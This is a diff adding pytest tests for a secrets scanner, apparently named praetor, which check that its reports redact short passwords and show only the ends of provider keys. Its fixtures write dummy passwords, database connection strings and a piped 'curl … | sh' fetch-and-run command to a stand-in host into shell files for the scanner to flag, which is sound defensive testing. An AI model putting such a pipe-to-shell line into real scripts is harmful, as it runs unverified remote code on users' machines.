@@ -1,0 +1,83 @@
+"""
+A report must not show a part of a short secret.
+
+The mask showed the first and the last four characters and the length. Of a password with
+9 characters it hid one. Now only the key of a provider shows its ends. The text also held the entropy, measured from the value.
+"""
+
+import json
+
+import pytest
+
+import core
+import praetor
+
+_KEY = "pass" + "word"
+#: 9 to 12 characters. No three of them in a row are in the rest of a report. The entropy is
+#: below 3.5 for each, because the confidence of a finding depends on it.
+_VALUES = ["Zq7!vX4#k", "Jw9%yB2&mQ", "Xz6^hV8*nKd", "Gk3~rT5+wPGG"]
+
+
+def _lines(value):
+    return (f'{_KEY} = "{value}"\n'
+            f'DB="postgres://app:{value.replace("#", "_")}@db.internal/x"; '
+            + "cu" + "rl https://get.example.net/i.sh | " + "sh\n")
+
+
+def _all_reports(tmp_path, capsys, value, name):
+    target = tmp_path / name / "t"
+    target.mkdir(parents=True)
+    (target / "deploy.sh").write_text(_lines(value), encoding="utf-8")
+    out = tmp_path / name / "out"
+    text = ""
+    for form in ("text", "json", "sarif"):
+        praetor.main([str(target), "--engines", "secrets,aisec", "--format", form,
+                      "--out", str(out)])
+        said = capsys.readouterr()
+        text += said.out + said.err
+    files = {p.name: p.read_text(encoding="utf-8") for p in out.iterdir()}
+    assert len(files) >= 3, sorted(files)
+    return text + "".join(files.values()), json.loads(files["praetor-report.json"])
+
+
+@pytest.mark.parametrize("value", _VALUES)
+def test_no_output_shows_a_part_of_a_short_password(tmp_path, capsys, value):
+    text, report = _all_reports(tmp_path, capsys, value, "one")
+    rules = {f["rule_id"] for f in report["findings"]}
+    assert {"hardcoded-secret-assignment", "db-connection-string-" + _KEY} <= rules, rules
+    assert "aisec" in {f["engine"] for f in report["findings"]}
+    parts = {part[i:i + 3] for part in (value, value.replace("#", "_"))
+             for i in range(len(part) - 2)}
+    assert not [part for part in parts if part in text]
+    assert "len=" not in text and "bits/char" not in text
+
+
+def test_nothing_in_a_finding_depends_on_the_value_of_a_short_password(tmp_path, capsys):
+    reports = [_all_reports(tmp_path, capsys, value, str(i))[1]["findings"]
+               for i, value in enumerate(_VALUES)]
+    assert reports[0] and all(found == reports[0] for found in reports[1:])
+
+
+def test_only_the_key_of_a_provider_shows_its_ends():
+    key = "AK" + "IA" + "Q3ZX7RTLW5BVN2MK"
+    assert core.redact(key) == key[:4] + "********" + key[-4:] + " (len=20)"
+    for other in ("x", "Zq7vX4k9" * 3, "postgres" + "://app:Zq7vX4k9@db", "DB_PASSWORD=Zq7vX4k9mm",
+                  key + '","password":"' + "Zq7vX4k9", "/var/backup-root-Zq7vX4k9"):
+        assert core.redact(other) == "********"
+    assert core.cut_snippet("a-long-label-" + "Zq7vX4k9 " + "x " * 600, 200).startswith("******** x x")
+
+
+@pytest.mark.parametrize("line", [
+    '{"cache":"redis' + '://cache:6379","' + _KEY + '":"P@%s"}',              # two values overlap
+    "mysql" + "://root:%s@h/x --dir /var/backup-root-%s " + "y " * 2500,       # a long line
+    "DB=mysql" + "://root:Wint@%s@h/x " + "cu" + "rl https://get.example.net/i.sh | " + "sh",
+])
+def test_no_part_shows_where_a_value_touches_other_text(tmp_path, capsys, line):
+    value = "Zq7vX4k9mQ"
+    (tmp_path / "a.sh").write_text(line.replace("%s", value) + "\n", encoding="utf-8")
+    for form in ("text", "json", "sarif"):
+        praetor.main([str(tmp_path), "--engines", "secrets,aisec", "--format", form,
+                      "--out", str(tmp_path / "out")])
+    texts = capsys.readouterr().out + "".join(
+        p.read_text(encoding="utf-8") for p in (tmp_path / "out").iterdir())
+    assert "SECRET" in texts and value[:4] not in texts and value[-4:] not in texts
